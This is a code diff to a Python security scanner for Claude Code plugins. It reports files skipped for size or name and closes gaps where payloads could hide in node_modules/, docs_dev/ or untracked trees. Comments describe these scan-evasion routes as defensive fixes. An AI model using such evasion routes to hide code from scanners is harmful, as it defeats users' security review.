+                # holds no invisible character; the owner ruled out a suppress exit for this case.
+                if suppressed or verdict == "info":
                     adj_sev = "info"
                 elif demoted:
                     adj_sev = "low"
@@ -3969,8 +4363,8 @@ def scan_content(content: str, file_path: str = "") -> list[dict[str, Any]]:
                         "ruleId": rule_id,
                         "severity": adj_sev,
                         "category": rule_cat,
-                        "name": rule_name,
-                        "description": rule_desc,
+                        "name": _ESCAPE_PROSE_INFO_NAME if verdict == "info" else rule_name,
+                        "description": _ESCAPE_PROSE_INFO_NAME if verdict == "info" else rule_desc,
                         "line": i + 1,
                         "lineContent": line.strip()[:200],
                         "match": reported,
@@ -3991,8 +4385,10 @@ def scan_content(content: str, file_path: str = "") -> list[dict[str, Any]]:
     secondary_findings.extend(_analyze_intent(lines, cb_map))
     secondary_findings.extend(_detect_secrets(lines))
     secondary_findings.extend(_detect_env_file_poison(lines))
+    secondary_findings.extend(_detect_concatenated_launchd_dir(lines))
     secondary_findings.extend(_detect_invisible_unicode(lines))
     secondary_findings.extend(_detect_repeated_token_padding(lines))
+    secondary_findings.extend(_detect_js_regex_redos(lines, file_path))
     secondary_findings.extend(_decode_and_scan_base64(lines))
     secondary_findings.extend(_decode_and_scan_escapes(lines))
 
@@ -4156,6 +4552,159 @@ _SKIP_IF_UNSHIPPED_DIRS: frozenset[str] = frozenset(
         ".trash",
     }
 )
+
+
+# TRDD-A3UDEFWS (S9): files above this size are not read by the catalog scan. Every such skip is
+# reported (``_size_skip_findings``): a skipped file is unknown, never clean.
+_MAX_SCAN_FILE_BYTES = 2_000_000
+_SIZE_SKIP_RULE_ID = "SKILLAUDIT_FILE_NOT_SCANNED_SIZE"
+# TRDD-0XYAXADY D4 / D6 coverage rows (``_executed_info_findings``, ``_name_skip_findings``), INFO only.
+_EXEC_BOUND_RULE_ID = "SKILLAUDIT_EXECUTED_WALK_BOUND"
+_EXEC_NONLITERAL_RULE_ID = "SKILLAUDIT_EXECUTED_PATH_NOT_LITERAL"
+_NAME_SKIP_RULE_ID = "SKILLAUDIT_NAME_SKIP_UNPROVEN"
+# Rules that state what the scan did NOT cover. A path predicate (test file, scratch folder) must
+# never drop one: that would turn a stated skip back into a silent one.
+_COVERAGE_RULE_IDS: frozenset[str] = frozenset(
+    {_SIZE_SKIP_RULE_ID, _EXEC_BOUND_RULE_ID, _EXEC_NONLITERAL_RULE_ID, _NAME_SKIP_RULE_ID}
+)
+
+
+def _size_skip_findings(plugin_root: Path, oversize: "list[Path]") -> list[dict[str, Any]]:
+    """One raw finding per file the size cap skipped (TRDD-A3UDEFWS).
+
+    "high" (MAJOR) for an executed mod file (the hooks module a hooks.json ``modules`` array names,
+    its import closure, its Client modules): CPV reads a hooks module up to 2 MiB (its own bound,
+    ``validate_hook._MOD_REGISTER_MAX_BYTES``), so a module between 2,000,000 bytes and 2 MiB used to
+    escape the catalog scan with nothing in the report. "warning" (non-blocking) for any other file,
+    the level validate_security gives its own size skip. If the executed-file lookup cannot be
+    imported the level is "high" (fail closed). Lazy import: this module stays stdlib-only at import.
+    """
+    try:
+        from cpv_validation_common import is_executed_mod_file  # noqa: PLC0415
+    except ImportError:
+        is_executed_mod_file = None  # type: ignore[assignment]
+    out: list[dict[str, Any]] = []
+    for p in oversize:
+        rel = _relativise(str(p), plugin_root)
+        try:
+            size = p.stat().st_size
+        except OSError:
+            size = -1
+        executed = True if is_executed_mod_file is None else is_executed_mod_file(plugin_root, p)
+        if executed:
+            name = (
+                f"File not scanned: {rel} is {size:,} bytes, over the {_MAX_SCAN_FILE_BYTES:,}-byte skillaudit "
+                "size cap, and it is an executed mod file (hooks module, its import closure or a Client module): "
+                "its contents are unknown and must not be treated as clean"
+            )
+        else:
+            name = (
+                f"File not scanned: {rel} is {size:,} bytes, over the {_MAX_SCAN_FILE_BYTES:,}-byte skillaudit "
+                "size cap; its contents were not checked by the catalog scan"
+            )
+        out.append(
+            {
+                "ruleId": _SIZE_SKIP_RULE_ID,
+                "severity": "high" if executed else "warning",
+                "category": "scan_coverage",
+                "name": name,
+                "description": name,
+                "line": 0,
+                "lineContent": "",
+                "match": "",
+                "suppressed": False,
+                "file": rel,
+            }
+        )
+    return out
+
+
+# TRDD-0XYAXADY D4 / D6: INFO rows that state what the scan could not follow or skipped by name. Never blocking
+# (severity "info"), never dropped by a path predicate (``_COVERAGE_RULE_IDS``). Rule ids sit with _SIZE_SKIP_RULE_ID.
+_NAME_SKIP_MAX_ROWS = 50
+_EXEC_INFO_FILE = "<executed-mod-files>"
+
+
+def _coverage_info_row(rule_id: str, name: str, rel: str) -> dict[str, Any]:
+    """One raw INFO finding (the same shape as ``_size_skip_findings`` rows)."""
+    return {
+        "ruleId": rule_id,
+        "severity": "info",
+        "category": "scan_coverage",
+        "name": name,
+        "description": name,
+        "line": 0,
+        "lineContent": "",
+        "match": "",
+        "suppressed": False,
+        "file": rel,
+    }
+
+
+def _executed_info_findings(plugin_root: Path) -> list[dict[str, Any]]:
+    """D4: a bound hit of the executed-file walk, and each import/require/Client path that is not a string literal.
+
+    WHY: files past a bound, or loaded through a computed path, get no executed-file treatment (no exception from
+    the name skips, the test-path rules or the size severity), so the gap is stated, not silent. validate_security
+    states the same items in ``scan_all_files``; this covers the skillaudit-only path.
+    """
+    try:
+        from cpv_validation_common import executed_mod_files  # noqa: PLC0415
+    except ImportError:
+        return []
+    found = executed_mod_files(plugin_root)
+    out = [
+        _coverage_info_row(
+            _EXEC_BOUND_RULE_ID,
+            f"Executed mod files: {note}; files past this point get no executed-file treatment",
+            _EXEC_INFO_FILE,
+        )
+        for note in found.notes
+    ]
+    for item in found.unfollowed:
+        rel = item.split(" line ", 1)[0] if " line " in item else _EXEC_INFO_FILE
+        out.append(
+            _coverage_info_row(
+                _EXEC_NONLITERAL_RULE_ID,
+                f"Executed mod files: {item}; the file it loads cannot be followed and gets no executed-file treatment",
+                rel,
+            )
+        )
+    return out
+
+
+def _git_unproven(plugin_root: Path) -> bool:
+    """True iff git cannot vouch for the tree (TRDD-AQDK6633 ``git_proves_tree`` is None; any error counts)."""
+    try:
+        from cpv_validation_common import git_proves_tree  # noqa: PLC0415
+
+        return git_proves_tree(plugin_root) is None
+    except Exception:  # noqa: BLE001 - an unreadable git state proves nothing
+        return True
+
+
+def _name_skip_findings(name_skipped: "dict[str, int]") -> list[dict[str, Any]]:
+    """D6: one INFO row per directory the Tier 1 name skip dropped on a tree git cannot vouch for.
+
+    WHY (owner rule, no silent skip): skillaudit keeps skipping node_modules-style names there (scan cost; decision
+    D6 of TRDD-0XYAXADY, re-askable), so each skipped directory is named with its file count. Capped rows.
+    """
+    out: list[dict[str, Any]] = []
+    items = sorted(name_skipped.items())
+    for rel_dir, count in items[:_NAME_SKIP_MAX_ROWS]:
+        name = (
+            f"Not scanned by skillaudit: {rel_dir}/ ({count} files) skipped by its name; git cannot vouch for "
+            "this tree, so nothing proves these files do not ship"
+        )
+        out.append(_coverage_info_row(_NAME_SKIP_RULE_ID, name, rel_dir))
+    if len(items) > _NAME_SKIP_MAX_ROWS:
+        rest = items[_NAME_SKIP_MAX_ROWS:]
+        name = (
+            f"Not scanned by skillaudit: {len(rest)} more directories ({sum(c for _d, c in rest)} files) "
+            "skipped by name on a tree git cannot vouch for (rows capped)"
+        )
+        out.append(_coverage_info_row(_NAME_SKIP_RULE_ID, name, _EXEC_INFO_FILE))
+    return out
 
 
 # Issue #42: hash-anchored skip for plugins that ship byte-identical copies
@@ -4322,7 +4871,9 @@ def _file_is_scannable(p: Path) -> bool:
     return True
 
 
-def _iter_scannable_files(plugin_root: Path) -> Iterable[Path]:
+def _iter_scannable_files(
+    plugin_root: Path, oversize: "list[Path] | None" = None, name_skipped: "dict[str, int] | None" = None
+) -> Iterable[Path]:
     """Yield candidate files under plugin_root, skipping vendored / build dirs
     AND any path the plugin's `.gitignore` would exclude (issue #37).
 
@@ -4344,10 +4895,19 @@ def _iter_scannable_files(plugin_root: Path) -> Iterable[Path]:
             yield plugin_root
         return
     unshipped, path_is_unshipped = _unshipped_lookup(plugin_root)
+    executed = _executed_scan_set(plugin_root)
     for p in plugin_root.rglob("*"):
         if not p.is_file():
             continue
-        if _file_passes_scan_filters(p, plugin_root, unshipped, path_is_unshipped):
+        if _file_passes_scan_filters(
+            p,
+            plugin_root,
+            unshipped,
+            path_is_unshipped,
+            oversize=oversize,
+            executed=executed,
+            name_skipped=name_skipped,
+        ):
             yield p
 
 
@@ -4372,19 +4932,84 @@ def _unshipped_lookup(
     """
     try:
         from cpv_validation_common import (  # noqa: PLC0415
+            git_proves_tree,
             gitignored_unshipped_paths,
             path_is_unshipped,
         )
     except ImportError:
         return None, None
+    # TRDD-AQDK6633 WHY (scan evasion): the gitignored-AND-untracked skip needs a REAL repository (commit + tracked
+    # file). A bare init, staged files with no commit, or an empty commit prove nothing is untracked: skip nothing.
+    if git_proves_tree(plugin_root) is None:
+        return None, path_is_unshipped
     return gitignored_unshipped_paths(plugin_root), path_is_unshipped
 
 
+# TRDD-AQDK6633: package-tree names whose files are skipped only when git does not track them.
+_TRACKED_AWARE_SKIP_DIRS: frozenset[str] = frozenset(
+    {"node_modules", "vendor", ".venv", "venv", "env", ".tox", ".cache"}
+)
+
+
+def _tier1_name_skip_applies(rel_parts: tuple[str, ...], plugin_root: Path) -> bool:
+    """Does the Tier 1 NAME skip drop the path whose root-relative parts are ``rel_parts``?
+
+    WHY (scan evasion): a tracked file ships whatever its folder is called, so a package-tree name
+    (``_TRACKED_AWARE_SKIP_DIRS``) never drops a file git PROVES tracked. VCS and tool-cache names (``__pycache__``,
+    ``.mypy_cache``, ...) stay skipped unconditionally; ``.git`` is skipped only in a real repository, because in
+    a tree git cannot vouch for (no git, no commit, nothing tracked, an archive) it is ordinary shipped content.
+    """
+    hits = {part for part in rel_parts if part in _ALWAYS_SKIP_DIRS}
+    try:
+        from cpv_validation_common import git_proves_tree  # noqa: PLC0415
+
+        proven = git_proves_tree(plugin_root)
+    except Exception:  # noqa: BLE001 - an unreadable git state proves nothing
+        proven = None
+    if proven is None:
+        return bool(hits - {".git"})
+    if hits <= _TRACKED_AWARE_SKIP_DIRS and "/".join(rel_parts) in proven[0]:
+        return False
+    return True
+
+
+def _executed_scan_set(plugin_root: Path) -> "frozenset[Path] | None":
+    """Resolved paths of the executed mod files the walk must scan whatever their folder name.
+
+    TRDD-PXP6Y8V3 (S4) / TRDD-VZNART7G (S4b): ``executed_mod_scan_extras`` returns the hooks
+    modules, their import closure and Client modules — every one, except an untracked gitignored one
+    in a real repository (TRDD-AQDK6633 ``git_proves_tree``; TRDD-0XYAXADY D3). Lazy import keeps this
+    module stdlib-only at import time. None (nothing to except) when the lookup is unavailable.
+    """
+    try:
+        from cpv_validation_common import executed_mod_scan_extras  # noqa: PLC0415
+    except ImportError:
+        return None
+    out: set[Path] = set()
+    for extra in executed_mod_scan_extras(plugin_root):
+        try:
+            out.add(extra.resolve())
+        except (OSError, RuntimeError):
+            continue
+    return frozenset(out) if out else None
+
+
+def _is_executed(p: Path, executed: "frozenset[Path] | None") -> bool:
+    """True iff ``p`` resolves to a file in ``executed`` (resolved only when there is a set to test)."""
+    if not executed:
+        return False
+    try:
+        return p.resolve() in executed
+    except (OSError, RuntimeError):
+        return False
 def _file_passes_scan_filters(
     p: Path,
     plugin_root: Path,
     unshipped: set[str] | None,
     path_is_unshipped: "Callable[[str, set[str]], bool] | None",
+    oversize: "list[Path] | None" = None,
+    executed: "frozenset[Path] | None" = None,
+    name_skipped: "dict[str, int] | None" = None,
 ) -> bool:
     """The FULL per-file suppression chain — the ONE definition.
 
@@ -4413,8 +5038,22 @@ def _file_passes_scan_filters(
             rel_parts = p.relative_to(plugin_root.resolve()).parts
         except ValueError:
             rel_parts = ()
-    # Tier 1 — VCS/cache/package cruft: skip unconditionally.
-    if any(part in _ALWAYS_SKIP_DIRS for part in rel_parts):
+    # Tier 1 — VCS/cache/package cruft: skipped by NAME, but (TRDD-AQDK6633, scan evasion) never a file git PROVES
+    # tracked under a package-tree name (node_modules/, vendor/ ...), and `.git` itself is skipped only in a real repository;
+    # never an executed mod file either (TRDD-PXP6Y8V3 / TRDD-VZNART7G: Claude Code runs a hooks module wherever its
+    # hooks.json names it).
+    if (
+        any(part in _ALWAYS_SKIP_DIRS for part in rel_parts)
+        and _tier1_name_skip_applies(rel_parts, plugin_root)
+        and not _is_executed(p, executed)
+    ):
+        # TRDD-0XYAXADY D6: on a tree git cannot vouch for the skip is stated (one INFO row per skipped directory),
+        # never silent. In a real repository the skipped path is provably untracked, so no row.
+        if name_skipped is not None and _git_unproven(plugin_root):
+            cut = next((i for i, part in enumerate(rel_parts) if part in _ALWAYS_SKIP_DIRS and part != ".git"), None)
+            if cut is not None:
+                key = "/".join(rel_parts[: cut + 1])
+                name_skipped[key] = name_skipped.get(key, 0) + 1
         return False
     # Tier 2 — conventionally-gitignored dev/output/private dirs: skip by
     # NAME only when git cannot prove shipped-ness (no git → conservative,
@@ -4430,9 +5069,9 @@ def _file_passes_scan_filters(
     # Tool caches regenerated at any depth (__pycache__, node_modules, ...) live in _ALWAYS_SKIP_DIRS (Tier 1).
     # rel_parts[0] only when non-empty: an indexed rel_parts[:1] guard is not narrowed by
     # pyright (it saw tuple[()] and blocked the v5.31.0 publish with a MINOR).
-    first_part = rel_parts[0] if rel_parts else None
-    if unshipped is None and first_part in _SKIP_IF_UNSHIPPED_DIRS:
-        return False
+    # TRDD-AQDK6633 WHY (scan evasion): when git cannot prove shipped-ness (no git, no commit, nothing tracked) the
+    # present tree IS the artifact, so a Tier 2 name (dist/, build/, docs_dev/, reports/ ...) is scanned, not skipped by
+    # name. (The old rule skipped it here; an installed tree with no .git could hide a payload under docs_dev/.)
     # Point 1 (v2.114.0) — scan EVERY text file, not a 14-suffix
     # allowlist. Text → always scanned; binary → scanned by the binary
     # scanner when enabled, else skipped. Closes the arbitrary-extension
@@ -4448,10 +5087,18 @@ def _file_passes_scan_filters(
     # stops the work whose result is thrown away.
     if unshipped is not None and path_is_unshipped is not None:
         rel = "/".join(rel_parts)
-        if rel and path_is_unshipped(rel, unshipped):
+        # TRDD-VZNART7G (c): an unshipped (gitignored, untracked) path is in ``executed`` only with no
+        # REAL repository (a .git with no commit or nothing tracked counts as absent, owner answer on
+        # TRDD-AQDK6633); an untracked gitignored module in a real repository (case (b)) is not in it.
+        if rel and path_is_unshipped(rel, unshipped) and not _is_executed(p, executed):
             return False
+    # TRDD-A3UDEFWS (S9): a size skip is never silent. The skipped path goes to the caller's
+    # ``oversize`` sink and the scan entry points report it (MAJOR for an executed mod file, which
+    # CPV itself reads up to 2 MiB, so a module between the two sizes escaped with no trace).
     try:
-        if p.stat().st_size > 2_000_000:
+        if p.stat().st_size > _MAX_SCAN_FILE_BYTES:
+            if oversize is not None:
+                oversize.append(p)
             return False
     except OSError:
         return False
@@ -4470,7 +5117,12 @@ def _file_passes_scan_filters(
     return True
 
 
-def filter_scannable_files(plugin_root: Path, files: "Iterable[Path]") -> list[Path]:
+def filter_scannable_files(
+    plugin_root: Path,
+    files: "Iterable[Path]",
+    oversize: "list[Path] | None" = None,
+    name_skipped: "dict[str, int] | None" = None,
+) -> list[Path]:
     """Reduce a caller-supplied file list to the ones the tree scan would scan.
 
     ``_iter_scannable_files`` is what applies the suppression chain (always-skip
@@ -4492,6 +5144,7 @@ def filter_scannable_files(plugin_root: Path, files: "Iterable[Path]") -> list[P
     order is stable and a symlinked duplicate is never scanned twice.
     """
     unshipped, path_is_unshipped = _unshipped_lookup(plugin_root)
+    executed = _executed_scan_set(plugin_root)
     kept: dict[Path, Path] = {}
     for p in files:
         try:
@@ -4499,7 +5152,15 @@ def filter_scannable_files(plugin_root: Path, files: "Iterable[Path]") -> list[P
                 continue
         except OSError:
             continue
-        if not _file_passes_scan_filters(p, plugin_root, unshipped, path_is_unshipped):
+        if not _file_passes_scan_filters(
+            p,
+            plugin_root,
+            unshipped,
+            path_is_unshipped,
+            oversize=oversize,
+            executed=executed,
+            name_skipped=name_skipped,
+        ):
             continue
         try:
             key = p.resolve()
@@ -4813,7 +5474,18 @@ def _scan_one_file_skillaudit(file_path: Path) -> list[dict[str, Any]]:
     # cached verdict of another path with the same bytes (README.md and SKILL.md score the same bytes differently).
     # None means this file is never cached: its verdict can read other files of the tree. The key is computed
     # only when the cache is on and under try/except, so a key failure can never break a scan.
-    cache_on = _cache_enabled()
+    # TRDD-BGE9FZBS (S5): whether this file is an executed mod file changes its verdict (no test-path
+    # suppression), and that depends on OTHER files (hooks.json, the importing module), so such a file
+    # is never cached. Only computed when the plugin root is known (the scan entry points set it).
+    executed_mod = False
+    if plugin_root_str:
+        try:
+            from cpv_validation_common import is_executed_mod_file  # noqa: PLC0415
+
+            executed_mod = is_executed_mod_file(Path(plugin_root_str), file_path)
+        except ImportError:
+            executed_mod = False
+    cache_on = _cache_enabled() and not executed_mod
     cache_key: str | None = None
     if cache_on:
         try:
@@ -4843,7 +5515,21 @@ def _scan_one_file_skillaudit(file_path: Path) -> list[dict[str, Any]]:
                 return findings_cached
             return [{"_skillaudit_sentinel": "scanned", "file": rel}]
 
-    findings = scan_content(content, rel)
+    # TRDD-S6NRURC3: the shell classifier resolves a persistence target against the SCANNED plugin root only
+    # (set by scan_path/scan_files), handed over in a thread-local slot so the public scan_content signature
+    # stays as pinned. With no root known: None, never the file's own folder, so the PERSISTENCE clear is not
+    # attempted. Restored in the finally so no later direct scan_content call inherits it.
+    prev_root = getattr(_SCAN_STATE, "plugin_root", None)
+    prev_executed = getattr(_SCAN_STATE, "executed_mod", False)
+    _SCAN_STATE.plugin_root = Path(plugin_root_str) if plugin_root_str else None
+    # TRDD-BGE9FZBS (S5): the TS classifier reads this slot so an executed mod file is never
+    # classed as a test (its test-file blanket suppression stays off for it).
+    _SCAN_STATE.executed_mod = executed_mod
+    try:
+        findings = scan_content(content, rel)
+    finally:
+        _SCAN_STATE.plugin_root = prev_root
+        _SCAN_STATE.executed_mod = prev_executed
     for f in findings:
         f["file"] = rel
 
@@ -4884,11 +5570,21 @@ def scan_path(plugin_root: Path) -> tuple[list[dict[str, Any]], int]:
     serial run. Below the threshold the legacy serial loop runs
     unchanged because pool-spawn cost dominates.
     """
-    files = list(_iter_scannable_files(plugin_root))
+    oversize: list[Path] = []
+    name_skipped: dict[str, int] = {}
+    files = list(_iter_scannable_files(plugin_root, oversize=oversize, name_skipped=name_skipped))
+    # TRDD-A3UDEFWS: every size skip is reported, also when nothing else is scannable. TRDD-0XYAXADY D4/D6: so are
+    # the executed-file walk gaps and the name skips on a tree git cannot vouch for (INFO rows).
+    skipped = (
+        _size_skip_findings(plugin_root, oversize)
+        + _executed_info_findings(plugin_root)
+        + _name_skip_findings(name_skipped)
+    )
     if not files:
-        return [], 0
+        return skipped, 0
 
-    return _scan_dispatch(plugin_root, files)
+    findings, files_scanned = _scan_dispatch(plugin_root, files)
+    return findings + skipped, files_scanned
 
 
 def scan_files(plugin_root: Path, files: "Iterable[Path]") -> tuple[list[dict[str, Any]], int]:
@@ -4909,11 +5605,21 @@ def scan_files(plugin_root: Path, files: "Iterable[Path]") -> tuple[list[dict[st
     anything — a caller whose set spans several roots (e.g. a plugin skill plus a
     user-scope ``~/.claude/skills`` skill) groups by root and calls once per root.
     """
-    scannable = filter_scannable_files(plugin_root, files)
+    oversize: list[Path] = []
+    name_skipped: dict[str, int] = {}
+    scannable = filter_scannable_files(plugin_root, files, oversize=oversize, name_skipped=name_skipped)
+    # TRDD-A3UDEFWS: every size skip is reported, also when nothing else is scannable. TRDD-0XYAXADY D4/D6: so are
+    # the executed-file walk gaps and the name skips on a tree git cannot vouch for (INFO rows).
+    skipped = (
+        _size_skip_findings(plugin_root, oversize)
+        + _executed_info_findings(plugin_root)
+        + _name_skip_findings(name_skipped)
+    )
     if not scannable:
-        return [], 0
+        return skipped, 0
 
-    return _scan_dispatch(plugin_root, scannable)
+    findings, files_scanned = _scan_dispatch(plugin_root, scannable)
+    return findings + skipped, files_scanned
 
 
 def _scan_dispatch(plugin_root: Path, files: list[Path]) -> tuple[list[dict[str, Any]], int]:
@@ -5240,7 +5946,12 @@ def report_findings(
     for finding in result.findings:
         line = finding.line_number
         rel = _relativise(finding.file_path, plugin_path)
-        if should_skip is not None and should_skip(finding.file_path or rel, line):
+        # TRDD-A3UDEFWS: a coverage row (a stated skip) is never dropped by a path predicate.
+        if (
+            should_skip is not None
+            and finding.rule_id not in _COVERAGE_RULE_IDS
+            and should_skip(finding.file_path or rel, line)
+        ):
             continue
         # Ignored-marker rows are informational only (see scan_content).
         if finding.rule_id == _CONSENT_MARKER_RULE_ID:
